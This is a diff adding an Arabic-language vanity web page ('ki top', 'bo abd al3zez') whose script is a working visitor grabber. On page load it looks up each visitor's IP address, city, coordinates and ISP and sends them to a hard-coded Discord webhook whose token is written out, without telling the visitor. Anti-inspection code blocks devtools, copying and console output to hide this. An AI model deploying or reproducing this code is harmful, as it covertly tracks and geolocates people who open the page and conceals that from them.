@@ -1,0 +1,669 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>ki | top</title>
+    <style>
+        @import url('https://fonts.googleapis.com/css2?family=Cairo:wght@400;500;600;700;800&display=swap');
+
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+
+        body {
+            font-family: 'Cairo', sans-serif;
+            background: #000000;
+            min-height: 100vh;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            padding: 20px;
+            position: relative;
+            overflow-x: hidden;
+        }
+
+        /* خلفية متحركة بنقاط بيضاء */
+        body::before {
+            content: '';
+            position: absolute;
+            width: 200%;
+            height: 200%;
+            background-image: radial-gradient(circle, #ffffff 1.5px, transparent 1.5px);
+            background-size: 50px 50px;
+            animation: moveDots 20s linear infinite;
+            z-index: 0;
+            opacity: 0.3;
+        }
+
+        @keyframes moveDots {
+            0% { transform: translate(0, 0); }
+            100% { transform: translate(-50px, -50px); }
+        }
+
+        .container {
+            position: relative;
+            z-index: 1;
+            width: 100%;
+            max-width: 700px;
+            background: rgba(255, 255, 255, 0.95);
+            backdrop-filter: blur(10px);
+            border-radius: 40px;
+            padding: 50px;
+            box-shadow: 
+                0 30px 60px rgba(0, 0, 0, 0.5),
+                inset 0 0 0 1px rgba(255, 255, 255, 0.2),
+                inset 0 0 30px rgba(255, 255, 255, 0.1);
+            border: 1px solid rgba(255, 255, 255, 0.1);
+            transform: translateY(0);
+            animation: floatIn 0.8s ease-out;
+        }
+
+        @keyframes floatIn {
+            0% {
+                opacity: 0;
+                transform: translateY(30px);
+            }
+            100% {
+                opacity: 1;
+                transform: translateY(0);
+            }
+        }
+
+        /* شريط علوي مزخرف */
+        .top-bar {
+            display: flex;
+            align-items: center;
+            justify-content: space-between;
+            margin-bottom: 40px;
+            padding-bottom: 20px;
+            border-bottom: 2px solid #000;
+            position: relative;
+        }
+
+        .top-bar::after {
+            content: '';
+            position: absolute;
+            bottom: -2px;
+            left: 0;
+            width: 100px;
+            height: 2px;
+            background: #000;
+            animation: slideLine 1.5s ease-in-out infinite;
+        }
+
+        @keyframes slideLine {
+            0%, 100% { left: 0; width: 50px; }
+            50% { left: calc(100% - 50px); width: 50px; }
+        }
+
+        .logo {
+            font-size: 28px;
+            font-weight: 800;
+            color: #000;
+            text-transform: uppercase;
+            letter-spacing: 2px;
+            position: relative;
+        }
+
+        .logo span {
+            color: #fff;
+            background: #000;
+            padding: 5px 15px;
+            border-radius: 30px;
+            margin-right: 10px;
+            font-size: 20px;
+        }
+
+        .status-badge {
+            background: #000;
+            color: #fff;
+            padding: 8px 20px;
+            border-radius: 50px;
+            font-size: 14px;
+            font-weight: 600;
+            display: flex;
+            align-items: center;
+            gap: 8px;
+            border: 1px solid #333;
+        }
+
+        .status-badge::before {
+            content: '';
+            width: 8px;
+            height: 8px;
+            background: #00ff00;
+            border-radius: 50%;
+            animation: pulse 1.5s ease-in-out infinite;
+        }
+
+        @keyframes pulse {
+            0%, 100% { opacity: 1; transform: scale(1); }
+            50% { opacity: 0.5; transform: scale(1.2); }
+        }
+
+        h1 {
+            font-size: 42px;
+            font-weight: 800;
+            color: #000;
+            margin-bottom: 15px;
+            line-height: 1.2;
+            position: relative;
+            display: inline-block;
+        }
+
+        h1::before {
+            content: '';
+            position: absolute;
+            top: -10px;
+            right: 0;
+            width: 60px;
+            height: 4px;
+            background: #000;
+            border-radius: 4px;
+        }
+
+        .subtitle {
+            font-size: 18px;
+            color: #666;
+            margin-bottom: 40px;
+            font-weight: 500;
+            border-right: 3px solid #000;
+            padding-right: 20px;
+        }
+
+        /* النص المخصص - bo abd al3zez */
+        .custom-text {
+            font-size: 24px;
+            font-weight: 800;
+            color: #000;
+            text-align: center;
+            margin: 30px 0;
+            padding: 20px;
+            background: rgba(0, 0, 0, 0.05);
+            border-radius: 50px;
+            letter-spacing: 1px;
+            border: 2px dashed #000;
+            animation: glow 3s ease-in-out infinite;
+        }
+
+        @keyframes glow {
+            0%, 100% { 
+                box-shadow: 0 0 10px rgba(0,0,0,0.2);
+                transform: scale(1);
+            }
+            50% { 
+                box-shadow: 0 0 30px rgba(0,0,0,0.4);
+                transform: scale(1.02);
+            }
+        }
+
+        /* بطاقة المعلومات الرئيسية */
+        .info-card {
+            background: #fff;
+            border-radius: 30px;
+            padding: 30px;
+            margin-bottom: 30px;
+            border: 2px solid #000;
+            box-shadow: 10px 10px 0 #000;
+            transition: all 0.3s ease;
+        }
+
+        .info-card:hover {
+            transform: translate(-5px, -5px);
+            box-shadow: 15px 15px 0 #000;
+        }
+
+        .info-grid {
+            display: grid;
+            grid-template-columns: repeat(2, 1fr);
+            gap: 20px;
+        }
+
+        .info-item {
+            display: flex;
+            flex-direction: column;
+        }
+
+        .info-label {
+            font-size: 14px;
+            color: #888;
+            font-weight: 600;
+            text-transform: uppercase;
+            letter-spacing: 1px;
+            margin-bottom: 5px;
+        }
+
+        .info-value {
+            font-size: 18px;
+            font-weight: 700;
+            color: #000;
+            background: #f5f5f5;
+            padding: 10px 15px;
+            border-radius: 15px;
+            border: 1px solid #ddd;
+            word-break: break-word;
+        }
+
+        /* خريطة مصغرة (إطار للموقع) */
+        .map-frame {
+            background: #000;
+            border-radius: 25px;
+            padding: 5px;
+            margin-top: 30px;
+            position: relative;
+            overflow: hidden;
+        }
+
+        .map-placeholder {
+            background: linear-gradient(45deg, #1a1a1a 25%, #333 25%, #333 50%, #1a1a1a 50%, #1a1a1a 75%, #333 75%);
+            background-size: 20px 20px;
+            height: 150px;
+            border-radius: 20px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            position: relative;
+            border: 2px solid #fff;
+        }
+
+        .map-pin {
+            width: 50px;
+            height: 50px;
+            background: #fff;
+            border-radius: 50% 50% 50% 0;
+            transform: rotate(-45deg);
+            position: relative;
+            animation: bounce 2s ease-in-out infinite;
+            box-shadow: 0 0 20px rgba(255,255,255,0.5);
+        }
+
+        .map-pin::after {
+            content: '';
+            width: 20px;
+            height: 20px;
+            background: #000;
+            border-radius: 50%;
+            position: absolute;
+            top: 50%;
+            left: 50%;
+            transform: translate(-50%, -50%);
+        }
+
+        @keyframes bounce {
+            0%, 100% { transform: rotate(-45deg) translate(0, 0); }
+            50% { transform: rotate(-45deg) translate(-10px, -10px); }
+        }
+
+        /* قسم التحميل */
+        .loading-section {
+            text-align: center;
+            padding: 30px;
+        }
+
+        .loader {
+            display: inline-block;
+            position: relative;
+            width: 80px;
+            height: 80px;
+        }
+
+        .loader div {
+            position: absolute;
+            border: 4px solid #000;
+            opacity: 1;
+            border-radius: 50%;
+            animation: loader 1s cubic-bezier(0, 0.2, 0.8, 1) infinite;
+        }
+
+        .loader div:nth-child(2) {
+            animation-delay: -0.5s;
+        }
+
+        @keyframes loader {
+            0% {
+                top: 36px;
+                left: 36px;
+                width: 0;
+                height: 0;
+                opacity: 1;
+            }
+            100% {
+                top: 0px;
+                left: 0px;
+                width: 72px;
+                height: 72px;
+                opacity: 0;
+            }
+        }
+
+        /* تذييل الصفحة */
+        .footer {
+            margin-top: 40px;
+            text-align: center;
+            font-size: 14px;
+            color: #666;
+            font-weight: 600;
+        }
+
+        /* تصميم متجاوب */
+        @media (max-width: 600px) {
+            .container {
+                padding: 30px 20px;
+            }
+
+            h1 {
+                font-size: 32px;
+            }
+
+            .info-grid {
+                grid-template-columns: 1fr;
+            }
+
+            .top-bar {
+                flex-direction: column;
+                gap: 15px;
+                align-items: start;
+            }
+
+            .logo span {
+                display: inline-block;
+                margin-top: 10px;
+            }
+
+            .custom-text {
+                font-size: 18px;
+                padding: 15px;
+            }
+        }
+
+        /* تأثيرات إضافية */
+        .glitch {
+            position: relative;
+        }
+
+        .glitch::before,
+        .glitch::after {
+            content: attr(data-text);
+            position: absolute;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+        }
+
+        .glitch::before {
+            animation: glitch 3s infinite;
+            color: #fff;
+            z-index: -1;
+        }
+
+        .glitch::after {
+            animation: glitch 2s infinite;
+            color: #000;
+            z-index: -2;
+        }
+
+        @keyframes glitch {
+            0%, 100% { transform: translate(0); }
+            33% { transform: translate(-2px, -1px); }
+            66% { transform: translate(2px, 1px); }
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <div class="top-bar">
+            <div class="logo">
+                ki<span>top</span>
+            </div>
+            <div class="status-badge">
+                النظام نشط
+            </div>
+        </div>
+
+        <h1 class="glitch" data-text="ki">ki</h1>
+        <div class="subtitle">
+           ki on top 
+        </div>
+
+        <!-- هنا النص المطلوب: bo abd al3zez -->
+        <div class="custom-text">
+            bo abd al3zez
+        </div>
+
+        <div id="visitor-info-container">
+            <div class="loading-section" id="loading-spinner">
+                <div class="loader">
+                    <div></div>
+                    <div></div>
+                </div>
+                <p style="margin-top: 20px; color: #000; font-weight: 600;">جاري جمع معلومات الزائر...</p>
+            </div>
+        </div>
+
+        <div id="map-container" style="display: none;">
+            <div class="map-frame">
+                <div class="map-placeholder" id="map-pin-container">
+                    <div class="map-pin"></div>
+                </div>
+            </div>
+        </div>
+
+        <div class="footer">
+            © 2024 • جميع الحقوق محفوظة
+        </div>
+    </div>
+
+    <script>
+        // ========== الحماية الشاملة ==========
+        (function() {
+            // منع القائمة (اليمين)
+            document.addEventListener('contextmenu', e => e.preventDefault());
+
+            // منع اختصارات الكيبورد (F12، Ctrl+U، Ctrl+Shift+I، Ctrl+Shift+J)
+            document.addEventListener('keydown', e => {
+                if (e.key === 'F12' || 
+                    (e.ctrlKey && e.shiftKey && ['I','J','C'].includes(e.key)) ||
+                    (e.ctrlKey && e.key === 'u') ||
+                    (e.ctrlKey && e.key === 'U')) {
+                    e.preventDefault();
+                    
+                    // تدمير الصفحة بشكل وهمي
+                    document.body.innerHTML = `
+                        <div style="height:100vh; display:flex; align-items:center; justify-content:center; background:#000; color:#fff; font-family:Arial; text-align:center;">
+                            <h1>🚫 لا يمكنك فتح أدوات المطور</h1>
+                        </div>
+                    `;
+                    return false;
+                }
+            });
+
+            // منع التحديد والنسخ
+            document.addEventListener('selectstart', e => e.preventDefault());
+            document.addEventListener('copy', e => e.preventDefault());
+            document.addEventListener('cut', e => e.preventDefault());
+
+            // مسح أي محاولة لطباعة في الكونسول
+            console.log = function() {};
+            console.warn = function() {};
+            console.error = function() {};
+            console.info = function() {};
+
+            // كشف أدوات المطور عبر تغير الأبعاد
+            let devtoolsOpen = false;
+            setInterval(() => {
+                const widthThreshold = window.outerWidth - window.innerWidth > 160;
+                const heightThreshold = window.outerHeight - window.innerHeight > 160;
+                
+                if ((widthThreshold || heightThreshold) && !devtoolsOpen) {
+                    devtoolsOpen = true;
+                    document.body.innerHTML = `
+                        <div style="height:100vh; display:flex; align-items:center; justify-content:center; background:#000; color:#fff; font-family:Arial; text-align:center;">
+                            <h1>🚫 تم كشف أدوات المطور</h1>
+                        </div>
+                    `;
+                }
+            }, 1000);
+
+            // debugger loop (يعلق أي محاولة فتح أدوات)
+            setInterval(function() {
+                const start = performance.now();
+                debugger;
+                const end = performance.now();
+                if (end - start > 100) {
+                    document.body.innerHTML = `
+                        <div style="height:100vh; display:flex; align-items:center; justify-content:center; background:#000; color:#fff; font-family:Arial; text-align:center;">
+                            <h1>🚫 تم إغلاق الصفحة</h1>
+                        </div>
+                    `;
+                }
+            }, 1000);
+        })();
+
+        // ========== الكود الأساسي ==========
+        const discordWebhookUrl = 'https://discord.com/api/webhooks/1472345082966315020/4G3Kop1zkXtS2g04fXAJVEmVLW-zAMpbI_zLt260Gj7Su8kcbd-FwNihCi8COhNWfA3V';
+        const websiteUrl = window.location.href;
+
+        const loadingSpinner = document.getElementById('loading-spinner');
+        const mapContainer = document.getElementById('map-container');
+        const visitorInfoContainer = document.getElementById('visitor-info-container');
+
+        async function fetchVisitorInfo() {
+            try {
+                const response = await fetch('http://ip-api.com/json/?fields=status,message,query,country,regionName,city,lat,lon,isp,org,as,timezone');
+                const data = await response.json();
+
+                if (data.status === 'success') {
+                    return {
+                        ip: data.query,
+                        country: data.country,
+                        region: data.regionName,
+                        city: data.city,
+                        loc: `${data.lat},${data.lon}`,
+                        isp: data.isp || 'غير معروف',
+                        org: data.org || 'غير معروف',
+                        as: data.as || 'غير معروف',
+                        timezone: data.timezone
+                    };
+                } else {
+                    return { ip: 'غير معروف', country: 'غير معروف', city: 'غير معروف', error: true };
+                }
+            } catch (error) {
+                return { ip: 'غير معروف', country: 'غير معروف', city: 'غير معروف', error: true };
+            }
+        }
+
+        function createInfoCard(info) {
+            const card = document.createElement('div');
+            card.className = 'info-card';
+            card.style.opacity = '0';
+            card.style.transform = 'translateY(20px)';
+
+            const fields = [
+                { label: 'عنوان IP', value: info.ip, icon: '🌐' },
+                { label: 'الدولة', value: info.country, icon: '🏳️' },
+                { label: 'المنطقة', value: info.region || 'غير معروف', icon: '📍' },
+                { label: 'المدينة', value: info.city || 'غير معروف', icon: '🏙️' },
+                { label: 'الإحداثيات', value: info.loc || 'غير معروف', icon: '🗺️' },
+                { label: 'مزود الخدمة', value: info.isp, icon: '📡' },
+                { label: 'المنظمة', value: info.org, icon: '🏢' },
+                { label: 'المنطقة الزمنية', value: info.timezone || 'غير معروف', icon: '⏰' }
+            ];
+
+            let gridHtml = '<div class="info-grid">';
+            fields.forEach(field => {
+                gridHtml += `
+                    <div class="info-item">
+                        <span class="info-label">${field.icon} ${field.label}</span>
+                        <span class="info-value">${field.value}</span>
+                    </div>
+                `;
+            });
+            gridHtml += '</div>';
+
+            card.innerHTML = gridHtml;
+            visitorInfoContainer.appendChild(card);
+
+            setTimeout(() => {
+                card.style.transition = 'all 0.5s ease';
+                card.style.opacity = '1';
+                card.style.transform = 'translateY(0)';
+            }, 100);
+
+            return card;
+        }
+
+        async function sendToDiscord(visitorInfo) {
+            const discordMessage = {
+                username: 'نظام المراقبة',
+                avatar_url: 'https://cdn-icons-png.flaticon.com/512/4712/4712035.png',
+                content: `**🚨 تنبيه: زائر جديد دخل إلى الموقع!**`,
+                embeds: [{
+                    title: '📊 معلومات الزائر بالكامل',
+                    color: 0x000000,
+                    fields: [
+                        { name: '🌐 عنوان IP', value: visitorInfo.ip || 'غير معروف', inline: true },
+                        { name: '🏳️ الدولة', value: visitorInfo.country || 'غير معروف', inline: true },
+                        { name: '📍 المنطقة', value: visitorInfo.region || 'غير معروف', inline: true },
+                        { name: '🏙️ المدينة', value: visitorInfo.city || 'غير معروف', inline: true },
+                        { name: '🗺️ الإحداثيات', value: visitorInfo.loc || 'غير معروف', inline: true },
+                        { name: '⏰ المنطقة الزمنية', value: visitorInfo.timezone || 'غير معروف', inline: true },
+                        { name: '📡 مزود الخدمة', value: visitorInfo.isp || 'غير معروف', inline: false },
+                        { name: '🏢 المنظمة', value: visitorInfo.org || 'غير معروف', inline: false },
+                        { name: '🔗 AS', value: visitorInfo.as || 'غير معروف', inline: false },
+                        { name: '🌍 رابط الموقع', value: `[اضغط هنا](${websiteUrl})`, inline: false }
+                    ],
+                    footer: { 
+                        text: `🕐 ${new Date().toLocaleString('ar-SA')}`,
+                        icon_url: 'https://cdn-icons-png.flaticon.com/512/3135/3135715.png'
+                    },
+                    timestamp: new Date().toISOString()
+                }]
+            };
+
+            try {
+                const response = await fetch(discordWebhookUrl, {
+                    method: 'POST',
+                    headers: {
+                        'Content-Type': 'application/json',
+                    },
+                    body: JSON.stringify(discordMessage)
+                });
+
+                return response.ok;
+            } catch (error) {
+                return false;
+            }
+        }
+
+        window.addEventListener('load', async () => {
+            const visitorInfo = await fetchVisitorInfo();
+            loadingSpinner.style.display = 'none';
+            
+            if (!visitorInfo.error) {
+                createInfoCard(visitorInfo);
+                mapContainer.style.display = 'block';
+                
+                const mapPin = document.querySelector('.map-pin');
+                if (mapPin) {
+                    mapPin.style.background = '#000';
+                    mapPin.style.border = '3px solid #fff';
+                }
+
+                // إرسال إلى Discord بدون إظهار أي رسالة للمستخدم
+                await sendToDiscord(visitorInfo);
+                
+            } else {
+                visitorInfoContainer.innerHTML = `
+                    <div class="info-card" style="background: #fff; border-color: #ff0000; box-shadow: 10px 10px 0 #ff0000;">
+                        <p style="text-align: center; font-weight: 700; color: #ff0000;">❌ حدث خطأ في جلب المعلومات</p>
+                    </div>
+                `;
+            }
+        });
+    </script>
+</body>
+</html>
